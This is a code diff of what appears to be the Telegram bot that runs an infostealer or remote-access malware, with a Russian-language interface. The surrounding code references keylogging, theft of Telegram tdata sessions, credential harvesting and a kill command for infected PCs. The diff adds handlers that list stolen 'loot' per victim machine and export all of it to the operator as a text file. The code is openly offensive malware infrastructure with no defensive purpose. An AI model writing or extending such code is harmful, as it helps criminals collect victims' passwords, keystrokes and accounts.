@@ -348,7 +348,8 @@ class Bot:
         lines = [f"{time.strftime('%d.%m %H:%M', time.localtime(r['created_at']))} "
                  f"<code>{html.escape(r['agent_id'][:8])}</code> {html.escape(r['kind'])}: "
                  f"{html.escape(r['summary'])}" for r in rows]
-        await msg.answer("<b>Собранное</b>\n" + "\n".join(lines)[:3900])
+        await msg.answer("<b>Собранное</b>\n" + "\n".join(lines)[:3900],
+                         reply_markup=InlineKeyboardMarkup(inline_keyboard=[[btn("📤 Экспорт TXT", "loot_export")]]))
 
     async def cmd_tdata(self, msg: Message) -> None:
         """Разбор tdata: в ответ на zip-файл Telegram и/или /tdata <пароль>."""
@@ -516,6 +517,23 @@ class Bot:
     async def cb_keys(self, cq: CallbackQuery) -> None:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "keys", label="⌨️ лог клавиш")
+
+    async def cb_loot_pc(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        aid = self._cid(cq)
+        rows = await store.loot(aid, 30)
+        if not rows:
+            await self.say(cq, "Добычи с этого ПК нет")
+            return
+        lines = [f"{time.strftime('%d.%m %H:%M', time.localtime(r['created_at']))} "
+                 f"{html.escape(r['kind'])}: {html.escape(r['summary'])}" for r in rows]
+        await self.say(cq, "<b>Добыча</b>\n" + "\n".join(lines)[:3900])
+
+    async def cb_loot_export(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        rows = await store.loot(None, 500)
+        text = "\n".join(f"{r['created_at']} {r['agent_id']} {r['kind']}: {r['summary']}" for r in rows) or "пусто"
+        await cq.bot.send_document(cq.from_user.id, BufferedInputFile(text.encode(), filename="loot.txt"))
 
     async def cb_harvest(self, cq: CallbackQuery) -> None:
         await cq.answer()
@@ -825,6 +843,8 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("profile:"))(bot.cb_profile)
     r.callback_query(F.data.startswith("creds:"))(bot.cb_creds)
     r.callback_query(F.data.startswith("harvest:"))(bot.cb_harvest)
+    r.callback_query(F.data.startswith("loot:"))(bot.cb_loot_pc)
+    r.callback_query(F.data == "loot_export")(bot.cb_loot_export)
     r.callback_query(F.data.startswith("note:"))(bot.cb_note)
     r.callback_query(F.data.startswith("kill:"))(bot.cb_kill)
     return r
